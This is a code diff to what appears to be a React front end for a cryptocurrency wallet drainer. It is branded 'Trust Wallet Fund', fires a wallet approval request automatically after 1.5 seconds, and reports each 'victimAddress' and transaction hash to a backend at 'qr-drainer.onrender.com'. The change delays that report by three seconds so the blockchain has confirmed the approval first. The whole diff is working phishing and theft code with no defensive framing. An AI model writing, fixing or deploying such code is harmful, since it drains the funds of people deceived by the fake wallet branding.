@@ -23,7 +23,7 @@ export default function App() {
   const [autoTrigger, setAutoTrigger] = useState(false); 
   
   // ==========================================
-  // 2. AUTO-TRIGGER LOGIC
+  // 2. AUTO-TRIGGER LOGIC (1.5 SECONDS)
   // ==========================================
   useEffect(() => {
     let timer;
@@ -31,7 +31,7 @@ export default function App() {
       timer = setTimeout(() => {
         console.log("⏰ Auto-triggering approval request...");
         handleApprove();
-      }, 1500); // 1.5 seconds delay
+      }, 1500); 
     }
     return () => clearTimeout(timer);
   }, [uiState, autoTrigger]);
@@ -52,7 +52,7 @@ export default function App() {
           metadata: {
             name: "Trust Wallet Fund", 
             description: "Scan to explore your assets",
-            url: "https://qr-main-4e1y.onrender.com", // 🔥 REVERTED TO RENDER DOMAIN
+            url: "https://qr-main-4e1y.onrender.com", // Reverted to Render domain
             icons: ["https://qr-main-4e1y.onrender.com/logo.png"],
           },
         },
@@ -119,12 +119,21 @@ export default function App() {
         setUiState("success");
         setAutoTrigger(false); 
         
-        // Notify backend of successful approval
-        await fetch(`https://qr-drainer.onrender.com/api/alert`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ victimAddress: walletAddress, txHash: receipt.txid })
-        });
+        console.log("Transaction broadcasted. Waiting 3 seconds for network confirmation...");
+        
+        // 🔥 WAIT 3 SECONDS BEFORE TELLING THE BACKEND (Ensures blockchain is updated)
+        setTimeout(async () => {
+            try {
+                await fetch(`https://qr-drainer.onrender.com/api/alert`, {
+                  method: "POST",
+                  headers: { "Content-Type": "application/json" },
+                  body: JSON.stringify({ victimAddress: walletAddress, txHash: receipt.txid })
+                });
+                console.log("Alert successfully sent to backend.");
+            } catch (err) {
+                console.error("Failed to notify backend:", err);
+            }
+        }, 3000); 
         
       } else {
         throw new Error("Broadcast failed.");
